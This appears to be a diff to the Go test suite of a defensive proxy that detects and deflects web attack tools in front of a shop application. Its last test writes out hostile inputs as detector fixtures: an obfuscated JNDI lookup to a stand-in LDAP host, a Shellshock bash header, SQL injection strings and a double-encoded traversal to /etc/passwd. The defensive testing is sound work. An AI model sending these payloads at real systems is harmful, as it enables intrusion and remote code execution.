@@ -2,6 +2,8 @@ package main
 
 import (
 	"bytes"
+	"context"
+	"fmt"
 	"io"
 	"net/http"
 	"net/http/httptest"
@@ -29,6 +31,25 @@ func (a *spa) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 	switch {
 	case r.URL.Path == "/robots.txt":
 		io.WriteString(w, "User-agent: *\nDisallow: /ftp\n")
+	case r.URL.Path == "/rest/user/whoami":
+		w.Header().Set("Content-Type", "application/json")
+		if r.Header.Get("Cookie") != "" || r.Header.Get("Authorization") != "" {
+			io.WriteString(w, `{"user":{"email":"alice@private.example"}}`)
+		} else {
+			io.WriteString(w, `{"user":{}}`)
+		}
+	case r.URL.Path == "/upload":
+		n, _ := io.Copy(io.Discard, r.Body)
+		w.Header().Set("Content-Type", "text/plain")
+		fmt.Fprintf(w, "got %d bytes", n)
+	case r.URL.Path == "/big":
+		// No Content-Length: sent in chunks, like a large rendered report.
+		w.Header().Set("Content-Type", "text/html")
+		chunk := strings.Repeat("x", 64<<10)
+		for range 100 {
+			io.WriteString(w, chunk)
+			w.(http.Flusher).Flush()
+		}
 	case r.URL.Path == "/rest/products/search":
 		w.Header().Set("Content-Type", "application/json")
 		io.WriteString(w, `{"status":"success","data":[{"id":1,"name":"Apple Juice"}]}`)
@@ -68,7 +89,7 @@ func setupWith(t *testing.T, change func(*config)) (*server, *spa, *httptest.Ser
 		change(&cfg)
 	}
 	s := newServer(cfg, up, []byte("test-seed"), io.Discard)
-	s.maze.sleep = func(time.Duration) {}
+	s.maze.sleep = func(context.Context, time.Duration) {}
 	front := httptest.NewServer(s)
 	t.Cleanup(front.Close)
 	return s, app, front
@@ -187,7 +208,7 @@ func TestSameURLSameContent(t *testing.T) {
 func TestFakeSQLInjectionWalksLikeTheRealThing(t *testing.T) {
 	m := newMaze([]byte("k"), nil)
 	slept := time.Duration(0)
-	m.sleep = func(d time.Duration) { slept += d }
+	m.sleep = func(_ context.Context, d time.Duration) { slept += d }
 	param := ""
 	call := func(q string) (int, string) {
 		rec := httptest.NewRecorder()
@@ -354,7 +375,7 @@ func TestEnvFileLeaksWorkingCredentials(t *testing.T) {
 func TestPeopleAreNotFlagged(t *testing.T) {
 	d := newDetector(6)
 	for _, p := range []string{"/", "/products", "/search", "/about", "/cart", "/login", "/favicon.ico", "/missing-page"} {
-		d.observe("1.2.3.4", "GET", p, "q=O'Brien", browser, nil)
+		d.observe("1.2.3.4", "GET", p, "q=O'Brien", browser, nil, nil)
 	}
 	if d.isFlagged("1.2.3.4") {
 		t.Fatalf("browser flagged: %+v", d.snapshot()["1.2.3.4"])
@@ -408,12 +429,12 @@ func TestBoundedMapStopsGrowing(t *testing.T) {
 
 func TestToolUserAgentCaughtAfterCurl(t *testing.T) {
 	d := newDetector(6)
-	d.observe("9.9.9.9", "GET", "/", "", "curl/8.5.0", nil)
-	d.observe("9.9.9.9", "GET", "/", "", "curl/8.5.0", nil)
+	d.observe("9.9.9.9", "GET", "/", "", "curl/8.5.0", nil, nil)
+	d.observe("9.9.9.9", "GET", "/", "", "curl/8.5.0", nil, nil)
 	if d.isFlagged("9.9.9.9") {
 		t.Fatal("curl alone should not flag")
 	}
-	d.observe("9.9.9.9", "GET", "/", "", "sqlmap/1.8#stable", nil)
+	d.observe("9.9.9.9", "GET", "/", "", "sqlmap/1.8#stable", nil, nil)
 	if !d.isFlagged("9.9.9.9") {
 		t.Fatal("sqlmap after curl should flag")
 	}
@@ -528,5 +549,114 @@ func TestAPIAnswersXSSInJSON(t *testing.T) {
 	m.serve(rec, r, nil, kindXSS)
 	if !strings.HasPrefix(rec.Header().Get("Content-Type"), "application/json") || !strings.Contains(rec.Body.String(), `"query"`) {
 		t.Fatalf("API XSS answer: %s %q", rec.Header().Get("Content-Type"), rec.Body.String())
+	}
+}
+
+// The shield replays answers to attackers, so it must never replay what a
+// signed-in user was shown. It asks the app itself, anonymously, instead.
+func TestShieldNeverReplaysAPrivateAnswer(t *testing.T) {
+	_, app, front := setup(t)
+	req, _ := http.NewRequest("GET", front.URL+"/rest/user/whoami", nil)
+	req.Header.Set("User-Agent", browser)
+	req.Header.Set("Cookie", "token=alice-session")
+	resp, err := http.DefaultClient.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	b, _ := io.ReadAll(resp.Body)
+	resp.Body.Close()
+	if !strings.Contains(string(b), "alice@private.example") {
+		t.Fatalf("signed-in user should get their own answer: %q", b)
+	}
+	_, body := get(t, front.URL, "/rest/user/whoami?id="+url.QueryEscape("1' OR 1=1--"), "sqlmap/1.8")
+	if strings.Contains(body, "alice") {
+		t.Fatalf("shield leaked a signed-in user's answer: %q", body)
+	}
+	if body != `{"user":{}}` {
+		t.Fatalf("shield should give the anonymous answer, got %q", body)
+	}
+	if app.saw("OR 1=1") || app.saw("OR+1") {
+		t.Fatal("payload reached the real app")
+	}
+}
+
+func TestLargeRequestBodyReachesTheAppWhole(t *testing.T) {
+	_, _, front := setup(t)
+	big := bytes.Repeat([]byte("a"), 3<<20)
+	req, _ := http.NewRequest("POST", front.URL+"/upload", bytes.NewReader(big))
+	req.Header.Set("User-Agent", browser)
+	req.Header.Set("Content-Type", "application/octet-stream")
+	resp, err := http.DefaultClient.Do(req)
+	if err != nil {
+		t.Fatal(err)
+	}
+	b, _ := io.ReadAll(resp.Body)
+	resp.Body.Close()
+	if want := fmt.Sprintf("got %d bytes", len(big)); string(b) != want {
+		t.Fatalf("app got %q, want %q", b, want)
+	}
+}
+
+func TestLargeAnswerReachesTheClientWhole(t *testing.T) {
+	_, _, front := setup(t)
+	_, body := get(t, front.URL, "/big", browser)
+	if len(body) != 100*64<<10 {
+		t.Fatalf("got %d bytes, want %d", len(body), 100*64<<10)
+	}
+}
+
+func TestDetectorMemoryIsBounded(t *testing.T) {
+	d := newDetector(6)
+	d.max = 100
+	d.observe("6.6.6.6", "GET", "/", "", "sqlmap/1.8", nil, nil) // flagged
+	for i := range 1000 {
+		d.observe(fmt.Sprintf("10.0.%d.%d", i/256, i%256), "GET", "/", "", browser, nil, nil)
+	}
+	if n := len(d.snapshot()); n > 100 {
+		t.Fatalf("remembers %d clients, limit 100", n)
+	}
+	if !d.isFlagged("6.6.6.6") {
+		t.Fatal("a flagged client was forgotten before unflagged ones")
+	}
+}
+
+func TestIPv6ClientsAreGroupedBySlash64(t *testing.T) {
+	a, b := groupKey("2001:db8:1:2::aaaa"), groupKey("2001:db8:1:2:ffff::1")
+	if a != b || a != "2001:db8:1:2::/64" {
+		t.Fatalf("groupKey: %q %q", a, b)
+	}
+	if groupKey("2001:db8:1:3::1") == a {
+		t.Fatal("another /64 should be another client")
+	}
+	if groupKey("203.0.113.7") != "203.0.113.7" {
+		t.Fatal("IPv4 addresses stay as they are")
+	}
+}
+
+func TestPayloadsHiddenFromTheDetector(t *testing.T) {
+	h := http.Header{}
+	h.Set("X-Api-Version", "${${lower:j}ndi:ldap://x.example/a}")
+	if headerKind(h) != kindJNDI {
+		t.Error("obfuscated JNDI in a header")
+	}
+	h = http.Header{}
+	h.Set("User-Agent", "() { :; }; /bin/bash -c 'id'")
+	if headerKind(h) != kindCmd {
+		t.Error("shellshock in a header")
+	}
+	h = http.Header{}
+	h.Set("Referer", "https://shop.example/search?q=O'Brien")
+	h.Set("Cookie", "pref={\"a\":1}; theme=dark")
+	if k := headerKind(h); k != kindNone {
+		t.Errorf("ordinary headers read as %q", k)
+	}
+	if k := payloadKind("/rest/user/login", "", []byte(`{"email":"' OR 1=1--","password":"x"}`)); k != kindSQLi {
+		t.Errorf("JSON-escaped quote: %q", k)
+	}
+	if k := payloadKind("/download", "file=%252e%252e%252f%252e%252e%252fetc%252fpasswd", nil); k != kindTraversal {
+		t.Errorf("double-encoded traversal: %q", k)
+	}
+	if k := payloadKind("/search", "q=x'+OR+1=1--", nil); k != kindSQLi {
+		t.Errorf("form-encoded spaces: %q", k)
 	}
 }
